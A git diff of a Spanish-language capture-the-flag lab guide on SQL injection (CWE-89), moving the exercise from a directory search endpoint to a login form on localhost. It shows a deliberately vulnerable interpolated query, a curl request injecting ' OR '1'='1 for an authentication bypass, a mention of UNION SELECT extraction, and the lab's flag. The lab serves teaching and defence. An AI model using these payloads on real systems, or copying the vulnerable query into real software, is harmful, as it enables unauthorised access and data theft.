@@ -70,18 +70,20 @@ if (!targetPath.startsWith(baseDir)) {
 ## `02 // CWE-89: SQL_INJECTION (Acceso al SIU — /api/users/search)`
 
 ### Briefing de la Misión
-Con la estructura de la tabla `users` filtrada en la Fase 01, el estudiante se dirige a **Acceso** (`Ingreso para Estudiantes`) y apunta al buscador del directorio `/api/users/search`.
+Con la estructura de la tabla `users` filtrada en la Fase 01, el estudiante se dirige a **Acceso y directorio** y apunta al formulario de ingreso (`POST /api/users/login`) y, en el Día 2, al buscador `/api/users/search` y verificador silencioso `/api/users/check`.
 
 ### Fase Red Team — Alteración del AST SQL
 La consulta vulnerable interpola el input directamente:
 ```sql
-SELECT id, username, password, role, ssn FROM users WHERE username = '<ENTRADA>'
+SELECT id, username, password, role FROM users WHERE username = '<USUARIO>' AND password = '<CLAVE>'
 ```
-Inyecta el operador booleano clásico para forzar evaluación `TRUE` en toda la tabla:
+Inyecta el operador booleano clásico en el Login (`POST /api/users/login`) o en el Buscador (`GET /api/users/search`) para forzar evaluación `TRUE`:
 ```bash
-curl -s "http://localhost:8080/api/users/search?username=%27%20OR%20%271%27=%271&mode=vuln"
+curl -s -X POST http://localhost:8080/api/users/login \
+  -H "Content-Type: application/json" \
+  -d "{\"username\":\"' OR '1'='1\",\"password\":\"x\",\"mode\":\"vuln\"}"
 ```
-- **Impacto**: Se exponen las 5 cuentas del sistema (`admin_sec`, `agomez`, `mrodriguez`, `clopez`, `auditor_interno`) con sus contraseñas en texto plano y DNI/SSN.
+- **Impacto**: Se omite la verificación de contraseña (Auth Bypass). En el buscador del Día 2 (`/api/users/search`), se exponen las 5 cuentas del sistema (`admin_sec`, `agomez`, `mrodriguez`, `clopez`, `auditor_interno`) y la tabla secundaria `audit_secrets` vía `UNION SELECT`.
 - **Bandera CTF**: `FLAG{UNSL_SQLI_AUTH_BYPASS_2026}`.
 
 ### Fase Blue Team — Contención (`mode=safe`)
@@ -123,5 +125,5 @@ Ya autenticado dentro del SIU, utilizas el segundo indicio descubierto en `flag.
 ```text
 root@fsociety:~# ./verify_all_defenses.sh
 > ./mvnw test -Dtest=CiberlabSecurityTests
-[OK] 8/8 Purple Team assertions passed.
+[OK] 15/15 Purple Team assertions passed.
 ```
